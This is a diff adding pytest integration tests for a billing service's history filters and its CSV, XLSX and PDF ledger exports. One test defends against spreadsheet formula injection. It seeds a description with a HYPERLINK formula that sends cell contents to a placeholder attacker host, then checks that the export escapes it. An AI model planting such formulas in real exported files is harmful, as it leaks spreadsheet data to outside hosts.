@@ -1,6 +1,8 @@
 """Integration tests for carrier-owner billing (balance / topup / ledger)."""
 
+import re
 from datetime import UTC, datetime
+from io import BytesIO
 
 import pytest
 import stripe
@@ -11,13 +13,48 @@ from fleetmule_core.models.user import SystemRoleEnum, User
 from fleetmule_core.models.user_carrier_role import UserCarrierRole
 from fleetmule_core.services.billing import balance_service
 from httpx import AsyncClient
+from openpyxl import load_workbook
 from sqlmodel import select
 from sqlmodel.ext.asyncio.session import AsyncSession
 
 from src.core.security import get_password_hash
+from src.services import billing_export
 from tests.conftest import give_carrier_access
 
 pytestmark = pytest.mark.asyncio
+
+
+async def _statement_html(
+    client: AsyncClient, token: str, monkeypatch, *, params: dict
+) -> str:
+    """Download a ledger PDF and return the statement HTML it was rendered from.
+
+    Asserting on the HTML rather than the PDF bytes keeps the statement's figures
+    checkable without a PDF text extractor.
+    """
+    captured: dict[str, str] = {}
+    render = billing_export.render_statement_html
+
+    def _capture(*args, **kwargs) -> str:
+        captured["html"] = render(*args, **kwargs)
+        return captured["html"]
+
+    monkeypatch.setattr(billing_export, "render_statement_html", _capture)
+    res = await client.get(
+        "/api/v1/users/me/billing/ledger/export",
+        headers={"Authorization": f"Bearer {token}"},
+        params=params,
+    )
+    assert res.status_code == 200
+    assert res.content[:5] == b"%PDF-"
+    return captured["html"]
+
+
+def _meta_value(html: str, label: str) -> str:
+    """Read one label/value row out of the statement's metadata block."""
+    marker = f"<td class='label'>{label}</td><td>"
+    assert marker in html, f"{label!r} not in statement metadata"
+    return html.split(marker, 1)[1].split("</td>", 1)[0]
 
 
 async def _make_carrier(db: AsyncSession, usdot: str = "9990001") -> Client:
@@ -934,3 +971,413 @@ class TestAutoTopupCardValidation:
         assert body["enabled"] is True
         assert body["is_active"] is True
         assert body["payment_method_id"] == "pm_ok"
+
+
+class TestHistoryPeriodFilter:
+    """``start``/``end`` narrow the top-up + ledger lists to one period."""
+
+    async def _seed(self, db: AsyncSession, test_user, carrier_id: int) -> None:
+        for day, amount in ((1, 5000), (20, 7000)):
+            topup = Topup(
+                user_id=test_user.id,
+                amount_cents=amount,
+                status=TopupStatus.succeeded,
+            )
+            await topup.save(db)
+            # created_at is set by the mixin; move it into the target month.
+            topup.created_at = datetime(2026, 6, day, 12, 0, tzinfo=UTC)
+            await topup.save(db)
+
+            entry = await balance_service.credit(
+                db,
+                test_user.id,
+                amount,
+                entry_type=LedgerEntryType.topup,
+                description=f"Top-up {day}",
+                carrier_id=carrier_id,
+            )
+            entry.created_at = datetime(2026, 6, day, 12, 0, tzinfo=UTC)
+            await entry.save(db)
+
+    async def test_period_narrows_both_histories(
+        self, client: AsyncClient, db: AsyncSession, test_user, test_token: str
+    ):
+        carrier = await _make_carrier(db, usdot="9990101")
+        await give_carrier_access(db, test_user, carrier)
+        await self._seed(db, test_user, carrier.id)
+        headers = {"Authorization": f"Bearer {test_token}"}
+        window = {"start": "2026-06-10", "end": "2026-06-30"}
+
+        topups = await client.get(
+            "/api/v1/users/me/billing/topups", headers=headers, params=window
+        )
+        assert topups.status_code == 200
+        assert [t["amount_cents"] for t in topups.json()["items"]] == [7000]
+
+        ledger = await client.get(
+            "/api/v1/users/me/billing/ledger", headers=headers, params=window
+        )
+        assert ledger.status_code == 200
+        assert [e["amount_cents"] for e in ledger.json()["items"]] == [7000]
+
+    async def test_no_period_returns_everything(
+        self, client: AsyncClient, db: AsyncSession, test_user, test_token: str
+    ):
+        carrier = await _make_carrier(db, usdot="9990102")
+        await give_carrier_access(db, test_user, carrier)
+        await self._seed(db, test_user, carrier.id)
+
+        res = await client.get(
+            "/api/v1/users/me/billing/topups",
+            headers={"Authorization": f"Bearer {test_token}"},
+        )
+        assert res.status_code == 200
+        assert res.json()["total"] == 2
+
+
+class TestHistoryExports:
+    """The export endpoints render the filtered period in each format."""
+
+    async def _seed_ledger(self, db: AsyncSession, test_user, carrier_id: int) -> None:
+        await balance_service.credit(
+            db,
+            test_user.id,
+            5000,
+            entry_type=LedgerEntryType.topup,
+            description="Balance top-up",
+            carrier_id=carrier_id,
+        )
+        await balance_service.debit(
+            db,
+            test_user.id,
+            1895,
+            entry_type=LedgerEntryType.mvr,
+            description="MVR screening",
+            carrier_id=carrier_id,
+        )
+
+    async def test_ledger_csv_contains_rows(
+        self, client: AsyncClient, db: AsyncSession, test_user, test_token: str
+    ):
+        carrier = await _make_carrier(db, usdot="9990103")
+        await give_carrier_access(db, test_user, carrier)
+        await self._seed_ledger(db, test_user, carrier.id)
+
+        res = await client.get(
+            "/api/v1/users/me/billing/ledger/export",
+            headers={"Authorization": f"Bearer {test_token}"},
+            params={"format": "csv"},
+        )
+        assert res.status_code == 200
+        assert res.headers["content-type"].startswith("text/csv")
+        assert "attachment; filename=" in res.headers["content-disposition"]
+        body = res.content.decode("utf-8-sig")
+        assert "Date,Type,Carrier,Description,Amount,Balance" in body
+        assert "MVR screening" in body
+        assert "-18.95" in body
+
+    async def test_ledger_xlsx_and_pdf_render(
+        self, client: AsyncClient, db: AsyncSession, test_user, test_token: str
+    ):
+        carrier = await _make_carrier(db, usdot="9990104")
+        await give_carrier_access(db, test_user, carrier)
+        await self._seed_ledger(db, test_user, carrier.id)
+        headers = {"Authorization": f"Bearer {test_token}"}
+
+        xlsx = await client.get(
+            "/api/v1/users/me/billing/ledger/export",
+            headers=headers,
+            params={"format": "xlsx"},
+        )
+        assert xlsx.status_code == 200
+        assert xlsx.content[:2] == b"PK"  # zip container = xlsx
+
+        pdf = await client.get(
+            "/api/v1/users/me/billing/ledger/export",
+            headers=headers,
+            params={"format": "pdf"},
+        )
+        assert pdf.status_code == 200
+        assert pdf.content[:5] == b"%PDF-"
+
+    async def test_topup_export_honors_the_period(
+        self, client: AsyncClient, db: AsyncSession, test_user, test_token: str
+    ):
+        carrier = await _make_carrier(db, usdot="9990105")
+        await give_carrier_access(db, test_user, carrier)
+        for day, amount in ((1, 5000), (20, 7000)):
+            topup = Topup(
+                user_id=test_user.id,
+                amount_cents=amount,
+                status=TopupStatus.succeeded,
+            )
+            await topup.save(db)
+            topup.created_at = datetime(2026, 6, day, 12, 0, tzinfo=UTC)
+            await topup.save(db)
+
+        res = await client.get(
+            "/api/v1/users/me/billing/topups/export",
+            headers={"Authorization": f"Bearer {test_token}"},
+            params={"format": "csv", "start": "2026-06-10", "end": "2026-06-30"},
+        )
+        assert res.status_code == 200
+        body = res.content.decode("utf-8-sig")
+        assert "70.00" in body
+        assert "50.00" not in body
+
+    async def test_export_rejects_an_unknown_format(
+        self, client: AsyncClient, db: AsyncSession, test_user, test_token: str
+    ):
+        carrier = await _make_carrier(db, usdot="9990106")
+        await give_carrier_access(db, test_user, carrier)
+        res = await client.get(
+            "/api/v1/users/me/billing/ledger/export",
+            headers={"Authorization": f"Bearer {test_token}"},
+            params={"format": "docx"},
+        )
+        assert res.status_code == 422
+
+    async def test_export_requires_a_billing_manager(
+        self, client: AsyncClient, test_token: str
+    ):
+        res = await client.get(
+            "/api/v1/users/me/billing/topups/export",
+            headers={"Authorization": f"Bearer {test_token}"},
+        )
+        assert res.status_code == 403
+
+    async def test_end_date_covers_the_whole_day(
+        self, client: AsyncClient, db: AsyncSession, test_user, test_token: str
+    ):
+        """An inclusive end date must not cut its own last day off at midnight."""
+        carrier = await _make_carrier(db, usdot="9990107")
+        await give_carrier_access(db, test_user, carrier)
+        topup = Topup(
+            user_id=test_user.id, amount_cents=4200, status=TopupStatus.succeeded
+        )
+        await topup.save(db)
+        topup.created_at = datetime(2026, 6, 30, 18, 30, tzinfo=UTC)
+        await topup.save(db)
+
+        res = await client.get(
+            "/api/v1/users/me/billing/topups/export",
+            headers={"Authorization": f"Bearer {test_token}"},
+            params={"format": "csv", "start": "2026-06-01", "end": "2026-06-30"},
+        )
+        assert res.status_code == 200
+        assert "42.00" in res.content.decode("utf-8-sig")
+
+    async def test_inverted_period_is_rejected(
+        self, client: AsyncClient, db: AsyncSession, test_user, test_token: str
+    ):
+        carrier = await _make_carrier(db, usdot="9990108")
+        await give_carrier_access(db, test_user, carrier)
+        res = await client.get(
+            "/api/v1/users/me/billing/ledger",
+            headers={"Authorization": f"Bearer {test_token}"},
+            params={"start": "2026-06-30", "end": "2026-06-01"},
+        )
+        assert res.status_code == 422
+
+    async def test_text_cells_cannot_smuggle_a_formula(
+        self, client: AsyncClient, db: AsyncSession, test_user, test_token: str
+    ):
+        """A driver name reaches the ledger description — it must not run in Excel."""
+        carrier = await _make_carrier(db, usdot="9990109")
+        await give_carrier_access(db, test_user, carrier)
+        await balance_service.debit(
+            db,
+            test_user.id,
+            1895,
+            entry_type=LedgerEntryType.mvr,
+            description='=HYPERLINK("https://evil.example/"&A2,"Open")',
+            carrier_id=carrier.id,
+        )
+        headers = {"Authorization": f"Bearer {test_token}"}
+
+        csv_res = await client.get(
+            "/api/v1/users/me/billing/ledger/export",
+            headers=headers,
+            params={"format": "csv"},
+        )
+        assert csv_res.status_code == 200
+        assert "'=HYPERLINK" in csv_res.content.decode("utf-8-sig")
+
+        xlsx_res = await client.get(
+            "/api/v1/users/me/billing/ledger/export",
+            headers=headers,
+            params={"format": "xlsx"},
+        )
+        assert xlsx_res.status_code == 200
+        sheet = load_workbook(BytesIO(xlsx_res.content)).active
+        description = sheet.cell(row=2, column=4)  # Date, Type, Carrier, Description
+        assert description.data_type == "s"  # text — "f" would be a live formula
+        assert description.value.startswith("'=")
+
+    async def test_blank_text_cell_stays_blank(
+        self, client: AsyncClient, db: AsyncSession, test_user, test_token: str
+    ):
+        """Neutralization must not stamp an apostrophe onto an empty cell."""
+        carrier = await _make_carrier(db, usdot="9990110")
+        await give_carrier_access(db, test_user, carrier)
+        # No carrier_id, so the Carrier column renders as "".
+        await balance_service.credit(
+            db,
+            test_user.id,
+            5000,
+            entry_type=LedgerEntryType.topup,
+            description="Balance top-up",
+        )
+
+        res = await client.get(
+            "/api/v1/users/me/billing/ledger/export",
+            headers={"Authorization": f"Bearer {test_token}"},
+            params={"format": "csv"},
+        )
+        assert res.status_code == 200
+        body = res.content.decode("utf-8-sig")
+        assert ",,Balance top-up," in body
+        assert "'" not in body
+
+    async def test_spreadsheet_over_the_cap_is_refused(
+        self,
+        client: AsyncClient,
+        db: AsyncSession,
+        test_user,
+        test_token: str,
+        monkeypatch,
+    ):
+        """A spreadsheet is never silently truncated — it 413s instead."""
+        monkeypatch.setattr("src.api.v1.endpoints.billing._EXPORT_MAX_ROWS", 1)
+        carrier = await _make_carrier(db, usdot="9990111")
+        await give_carrier_access(db, test_user, carrier)
+        await self._seed_ledger(db, test_user, carrier.id)
+        headers = {"Authorization": f"Bearer {test_token}"}
+
+        for export_format in ("csv", "xlsx"):
+            res = await client.get(
+                "/api/v1/users/me/billing/ledger/export",
+                headers=headers,
+                params={"format": export_format},
+            )
+            assert res.status_code == 413, export_format
+            assert "Narrow the period" in res.json()["detail"]
+
+        # The PDF is a document, not a data dump: it still renders, truncated,
+        # with a note on the page saying so.
+        monkeypatch.setattr("src.services.billing_export.PDF_MAX_ROWS", 1)
+        html = await _statement_html(
+            client, test_token, monkeypatch, params={"format": "pdf"}
+        )
+        assert "Truncated to the first 1 rows" in html
+
+    async def test_statement_totals_describe_the_period(
+        self,
+        client: AsyncClient,
+        db: AsyncSession,
+        test_user,
+        test_token: str,
+        monkeypatch,
+    ):
+        """Closing balance/charges/credits are the period's, not today's."""
+        carrier = await _make_carrier(db, usdot="9990112")
+        await give_carrier_access(db, test_user, carrier)
+        for amount, day in ((10_000, 10), (-2_000, 12), (50_000, 25)):
+            if amount > 0:
+                entry = await balance_service.credit(
+                    db,
+                    test_user.id,
+                    amount,
+                    entry_type=LedgerEntryType.topup,
+                    description="Balance top-up",
+                    carrier_id=carrier.id,
+                )
+            else:
+                entry = await balance_service.debit(
+                    db,
+                    test_user.id,
+                    -amount,
+                    entry_type=LedgerEntryType.mvr,
+                    description="MVR screening",
+                    carrier_id=carrier.id,
+                )
+            entry.created_at = datetime(2026, 6, day, 12, 0, tzinfo=UTC)
+            await entry.save(db)
+
+        html = await _statement_html(
+            client,
+            test_token,
+            monkeypatch,
+            params={"format": "pdf", "start": "2026-06-01", "end": "2026-06-20"},
+        )
+        # Jun 25's $500 top-up is outside the window: it moves no figure here, and
+        # the closing balance is Jun 12's $80 — not the $580 the account holds now.
+        assert _meta_value(html, "Entries") == "2"
+        assert _meta_value(html, "Charges") == "$20.00"
+        assert _meta_value(html, "Credits") == "$100.00"
+        assert _meta_value(html, "Closing balance") == "$80.00"
+
+    async def test_export_does_not_create_a_billing_account(
+        self, client: AsyncClient, db: AsyncSession, test_user, test_token: str
+    ):
+        """A download is a read: it must not insert billing state (or call Stripe)."""
+        carrier = await _make_carrier(db, usdot="9990113")
+        await give_carrier_access(db, test_user, carrier)
+        assert await balance_service.get_account(db, test_user.id) is None
+
+        for path in ("topups", "ledger"):
+            for export_format in ("csv", "pdf"):
+                res = await client.get(
+                    f"/api/v1/users/me/billing/{path}/export",
+                    headers={"Authorization": f"Bearer {test_token}"},
+                    params={"format": export_format},
+                )
+                assert res.status_code == 200, (path, export_format)
+
+        assert await balance_service.get_account(db, test_user.id) is None
+
+    async def test_statement_sizes_every_cell_including_the_blank_ones(
+        self,
+        client: AsyncClient,
+        db: AsyncSession,
+        test_user,
+        test_token: str,
+        monkeypatch,
+    ):
+        """Every statement cell carries an explicit width (ENG-765).
+
+        xhtml2pdf sizes a column from its cells' explicit widths and, for a cell
+        with no content at all, falls back to that cell's padding — so a single
+        blank Carrier (a top-up belongs to the account, not a carrier) used to
+        collapse the whole Carrier column to ~4pt and print it on top of
+        Description.  The blank cell is the one that must be checked.
+        """
+        carrier = await _make_carrier(db, usdot="9990114")
+        await give_carrier_access(db, test_user, carrier)
+        await self._seed_ledger(db, test_user, carrier.id)
+        # No carrier_id: this entry's Carrier cell renders empty.
+        await balance_service.credit(
+            db,
+            test_user.id,
+            5000,
+            entry_type=LedgerEntryType.topup,
+            description="Balance top-up FM-000021",
+        )
+
+        html = await _statement_html(
+            client, test_token, monkeypatch, params={"format": "pdf"}
+        )
+        items = html.split('<table class="items">', 1)[1].split("</table>", 1)[0]
+        cells = re.findall(r"<(t[hd])\b([^>]*)>", items)
+        assert cells, "statement rendered no table cells"
+        for tag, attrs in cells:
+            assert "width='" in attrs, f"<{tag}{attrs}> has no width"
+
+        headers = re.findall(r"<th[^>]*width='([\d.]+)%'", items)
+        assert len(headers) == 6
+        assert sum(float(width) for width in headers) == pytest.approx(100)
+
+        # The blank Carrier cell is sized exactly like its own header.
+        carrier_width = re.search(r"<th class='' width='([^']+)'>Carrier<", items)
+        assert carrier_width, "Carrier header is missing its width"
+        assert f"<td class='' width='{carrier_width.group(1)}'></td>" in items
